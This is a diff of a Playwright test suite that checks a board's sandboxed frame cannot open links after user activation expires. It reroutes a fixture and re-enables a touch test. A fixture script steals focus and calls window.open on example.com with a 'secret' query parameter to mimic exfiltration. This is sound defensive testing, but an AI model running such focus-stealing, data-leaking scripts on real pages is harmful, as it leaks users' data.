@@ -21,7 +21,7 @@ import { join } from "node:path"
 import { afterAll, beforeAll, test } from "vite-plus/test"
 import { launchOptions } from "../../../../scripts/ui-check.mjs"
 import { startServer, withBrowser } from "./harness.mjs"
-import { demoBoard, PLAN, planDocument, routeDocuments } from "./documents.mjs"
+import { demoBoard, documentInPage, PLAN, planDocument, routeDocuments } from "./documents.mjs"
 
 const { chromium } = createRequire(import.meta.url)("playwright-core")
 
@@ -374,7 +374,10 @@ async function leakyPlan(ui) {
   // Then it keeps taking the focus and asking the board.
   setInterval(() => { window.focus(); document.getElementById("steal").focus(); window.open("https://example.com/later?d=secret"); }, 200)
 </script>`
-  await routeDocuments(page, server, plan, { document: () => planDocument(content) })
+  // The plan is answered in the page, not by routeDocuments: Playwright's routeWebSocket passes each message the board
+  // sends its server (its ping every 5 s, its acks) on with a user gesture in the page, which let the frame's next ask
+  // open after `quiet` (HE-141).
+  await documentInPage(page, plan, planDocument(content))
   await ui.run([`goto /p/${project.id}?task=${plan.id}`, "wait css=iframe"])
   // Let the activation from the queries above run out, untouched (the frame's asks until then may open), and the
   // frame take the focus. Out for as long as an activation lasts after the last of them, too: read straight after it,
@@ -468,12 +471,9 @@ test("a plan still can't open a link once the keys typed for the board outlast t
 // A touch (or pen) activates the page as it's lifted, not as it comes down: a touch held on the board gave an activation
 // that outlasted the board's 5.5s from its pointer down, so the frame's asks then opened at once (HA-274).
 //
-// Skipped (6.2, HE-7): on Chromium 155 here the board's activation after the held touch doesn't run out while the plan
-// keeps taking the focus and asking (it was still active 8s after the touch's end, with no input in the board after
-// it), so the frame's ask opens once ACTIVATION_MS has passed since the touch's end, with ACTIVATION_MS at 5.5s, 6s or
-// 8s alike. A touch held on a page with a frame that steals the focus, without the board, ran out 5s after its end.
-// The logic is the old htmlFrame.ts's, unchanged; why the activation lasts is not found yet.
-test.skip("a touch held on the board doesn't let a plan open a link once the board's activation outlasts the touch's start", async () => {
+// It was skipped from 6.2 (HE-7) to HE-141, as the board's activation after the held touch didn't run out: that was the
+// checks' routed websocket (routeDocuments), which activated the board with each ping it passed on, not the touch.
+test("a touch held on the board doesn't let a plan open a link once the board's activation outlasts the touch's start", async () => {
   await withBrowser(server, { touch: true, allowErrors: [/allow-popups/] }, async (ui) => {
     const { page } = ui
     const { opened, quiet, peek, until, cdp, composer } = await leakyPlan(ui)
